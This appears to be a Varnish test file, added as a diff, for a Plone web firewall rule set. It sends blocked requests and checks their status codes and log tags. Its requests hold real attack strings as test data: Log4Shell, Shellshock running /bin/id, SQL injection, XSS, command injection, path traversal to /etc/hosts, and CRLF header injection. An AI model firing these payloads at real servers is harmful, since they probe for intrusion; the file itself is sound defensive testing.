@@ -1,0 +1,384 @@
+varnishtest "plone_block_junk: each rule logs waf: and the standard terms, one line each"
+
+# One request for each rule, and for each kind of attack in a rule.  The
+# allowed log line is in allow_list.vtc, webdav and xmlrpc in
+# webdav_xmlrpc.vtc, classic-ui in classic_ui.vtc, ratelimit in ratelimit.vtc.
+
+server s1 {
+} -start
+
+varnish v1 -arg "-p vcc_feature=-err_unref" -vcl+backend {
+    include "plone/client.vcl";
+    include "plone/protection.vcl";
+
+    acl plone_proxies { "127.0.0.1"; }
+    sub plone_strip_proxies { call plone_strip_proxy; }
+    acl plone_purge { "127.0.0.1"; }
+
+    # body-size with a small body.
+    sub vcl_init {
+        var.global_set("plone_body_limit", "100B");
+    }
+
+    sub vcl_recv {
+        # The dollar and brace of Log4Shell are a macro in varnishtest: %24 is the dollar.
+        if (req.http.X-Test-UA) {
+            set req.http.User-Agent = regsub(req.http.X-Test-UA, "^%24", "$");
+        }
+        call plone_detect_client_ip;
+        call plone_block_junk;
+        return (synth(200, "allowed"));
+    }
+} -start
+
+logexpect l1 -v v1 -g request {
+    expect * * ReqURL {^/ua1$}
+    expect * = VCL_Log {^waf:user-agent$}
+    expect 0 = VCL_Log {^waf-attack:attack-reputation-scanner$}
+    expect 0 = VCL_Log {^waf-oat:OAT-011$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/ua2$}
+    expect * = VCL_Log {^waf:user-agent$}
+    expect 0 = VCL_Log {^waf-attack:attack-reputation-scanner$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-310$}
+    expect 0 = VCL_Log {^waf-oat:OAT-014$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/ua3$}
+    expect * = VCL_Log {^waf:user-agent$}
+    expect 0 = VCL_Log {^waf-attack:attack-reputation-scanner$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-310$}
+    expect 0 = VCL_Log {^waf-oat:OAT-014$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/ua4$}
+    expect * = VCL_Log {^waf:ua-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-sqli$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-89$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-66$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/ua5$}
+    expect * = VCL_Log {^waf:ua-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-rce$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-917$}
+    expect 0 = VCL_Log {^waf-cve:CVE-2021-44228$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/ua6$}
+    expect * = VCL_Log {^waf:ua-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-rce$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-78$}
+    expect 0 = VCL_Log {^waf-cve:CVE-2014-6271$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^proxy\.example:443$}
+    expect * = VCL_Log {^waf:method$}
+    expect 0 = VCL_Log {^waf-attack:attack-generic$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-441$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/m2$}
+    expect * = VCL_Log {^waf:method$}
+    expect 0 = VCL_Log {^waf-attack:attack-generic$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-107$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/a%ff$}
+    expect * = VCL_Log {^waf:utf-8$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-176$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/wp-login\.php$}
+    expect * = VCL_Log {^waf:software:wordpress$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-425$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-87$}
+    expect 0 = VCL_Log {^waf-oat:OAT-014$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/a/\.\./b$}
+    expect * = VCL_Log {^waf:characters$}
+    expect 0 = VCL_Log {^waf-attack:attack-lfi$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-22$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-126$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/a'%20union%20select%201$}
+    expect * = VCL_Log {^waf:characters$}
+    expect 0 = VCL_Log {^waf-attack:attack-sqli$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-89$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-66$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/a%0d%0aSet-Cookie:x$}
+    expect * = VCL_Log {^waf:characters$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-113$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/a%00$}
+    expect * = VCL_Log {^waf:characters$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-158$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/a%3cb$}
+    expect * = VCL_Log {^waf:characters$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-20$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/a,b,c,d$}
+    expect * = VCL_Log {^waf:not-a-url$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/index\.html\.bak$}
+    expect * = VCL_Log {^waf:scan$}
+    expect 0 = VCL_Log {^waf-attack:attack-lfi$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-530$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-87$}
+    expect 0 = VCL_Log {^waf-oat:OAT-014$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/\.git/config$}
+    expect * = VCL_Log {^waf:scan$}
+    expect 0 = VCL_Log {^waf-attack:attack-lfi$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-552$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-87$}
+    expect 0 = VCL_Log {^waf-oat:OAT-014$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/169\.254\.169\.254/latest$}
+    expect * = VCL_Log {^waf:scan$}
+    expect 0 = VCL_Log {^waf-attack:attack-ssrf$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-918$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-664$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/site\.tar$}
+    expect * = VCL_Log {^waf:scan-root$}
+    expect 0 = VCL_Log {^waf-attack:attack-lfi$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-552$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-87$}
+    expect 0 = VCL_Log {^waf-oat:OAT-014$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/portal_catalog$}
+    expect * = VCL_Log {^waf:system$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-749$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-1$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/%70age$}
+    expect * = VCL_Log {^waf:encoded$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-177$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q1\?q=1%20union%20select%201,2$}
+    expect * = VCL_Log {^waf:query-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-sqli$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-89$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-66$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q2\?q=%3Cscript%3Ealert\(1\)$}
+    expect * = VCL_Log {^waf:query-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-xss$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-79$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-63$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q3\?q=%24%7Bjndi%3Aldap$}
+    expect * = VCL_Log {^waf:query-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-rce$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-917$}
+    expect 0 = VCL_Log {^waf-cve:CVE-2021-44228$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q4\?q=a%01$}
+    expect * = VCL_Log {^waf:query-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-158$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q5\?q=%7B%7B7\*7%7D%7D$}
+    expect * = VCL_Log {^waf:query-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-ssti$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-1336$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q6\?%ADd\+allow_url_include=1$}
+    expect * = VCL_Log {^waf:query-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-injection-php$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-78$}
+    expect 0 = VCL_Log {^waf-cve:CVE-2024-4577$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q7\?q=;id$}
+    expect * = VCL_Log {^waf:query-attack$}
+    expect 0 = VCL_Log {^waf-attack:attack-rce$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-78$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-88$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q8\?f=\.\./\.\./etc/hosts$}
+    expect * = VCL_Log {^waf:query-files$}
+    expect 0 = VCL_Log {^waf-attack:attack-lfi$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-22$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-126$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q9\?portal_setup/manage_doImport:method=1$}
+    expect * = VCL_Log {^waf:query-system$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-749$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-1$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q10\?%70age:method=1$}
+    expect * = VCL_Log {^waf:query-system$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-177$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q11\?allowedRolesAndUsers_range=min$}
+    expect * = VCL_Log {^waf:query-catalog$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-639$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q12\?b_start:int=x$}
+    expect * = VCL_Log {^waf:b_start$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-20$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q13\?b_start:int=1\&b_start:int=2$}
+    expect * = VCL_Log {^waf:b_start$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-235$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-460$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/q14\?sort_on=a'b$}
+    expect * = VCL_Log {^waf:sort_on$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-20$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/b1$}
+    expect * = VCL_Log {^waf:body-charset$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-172$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/b2$}
+    expect * = VCL_Log {^waf:body-size$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-770$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/b3$}
+    expect * = VCL_Log {^waf:body-system$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-749$}
+    expect 0 = VCL_Log {^waf-capec:CAPEC-1$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/b4$}
+    expect * = VCL_Log {^waf:body-system$}
+    expect 0 = VCL_Log {^waf-attack:attack-protocol$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-177$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+    expect * * ReqURL {^/b5$}
+    expect * = VCL_Log {^waf:body-catalog$}
+    expect 0 = VCL_Log {^waf-cwe:CWE-639$}
+    expect 0 = VCL_Log {^waf-client:127\.0\.0\.1$}
+} -start
+
+client c1 {
+    txreq -url "/ua1" -hdr "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+    rxresp
+    expect resp.status == 403
+    txreq -url "/ua2" -hdr "User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
+    rxresp
+    expect resp.status == 403
+    txreq -url "/ua3" -hdr "User-Agent: Mozilla/5.0 (compatible; CensysInspect/1.1)"
+    rxresp
+    expect resp.status == 403
+    txreq -url "/ua4" -hdr "User-Agent: x union select 1"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/ua5" -hdr "X-Test-UA: %24{jndi:ldap://x/a}"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/ua6" -hdr "User-Agent: () { :; }; /bin/id"
+    rxresp
+    expect resp.status == 400
+    txreq -url "proxy.example:443" -req CONNECT
+    rxresp
+    expect resp.status == 405
+    txreq -url "/m2" -req TRACE
+    rxresp
+    expect resp.status == 405
+    txreq -url "/a%ff"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/wp-login.php"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/a/../b"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/a'%20union%20select%201"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/a%0d%0aSet-Cookie:x"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/a%00"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/a%3cb"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/a,b,c,d"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/index.html.bak"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/.git/config"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/169.254.169.254/latest"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/site.tar"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/portal_catalog"
+    rxresp
+    expect resp.status == 404
+    txreq -url "/%70age"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q1?q=1%20union%20select%201,2"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q2?q=%3Cscript%3Ealert(1)"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q3?q=%24%7Bjndi%3Aldap"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q4?q=a%01"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q5?q=%7B%7B7*7%7D%7D"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q6?%ADd+allow_url_include=1"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q7?q=;id"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q8?f=../../etc/hosts"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q9?portal_setup/manage_doImport:method=1"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q10?%70age:method=1"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q11?allowedRolesAndUsers_range=min"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q12?b_start:int=x"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q13?b_start:int=1&b_start:int=2"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/q14?sort_on=a'b"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/b1" -req POST -hdr "Content-Type: application/x-www-form-urlencoded; charset=utf-7" -body "a=1"
+    rxresp
+    expect resp.status == 415
+    txreq -url "/b2" -req POST -hdr "Content-Type: application/x-www-form-urlencoded" -body "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    rxresp
+    expect resp.status == 413
+    txreq -url "/b3" -req POST -hdr "Content-Type: application/x-www-form-urlencoded" -body "plone_utils/deleteObjectsByPaths:method=1"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/b4" -req POST -hdr "Content-Type: application/x-www-form-urlencoded" -body "a%70b=1"
+    rxresp
+    expect resp.status == 400
+    txreq -url "/b5" -req POST -hdr "Content-Type: application/x-www-form-urlencoded" -body "allowedRolesAndUsers=x"
+    rxresp
+    expect resp.status == 400
+} -run
+
+logexpect l1 -wait
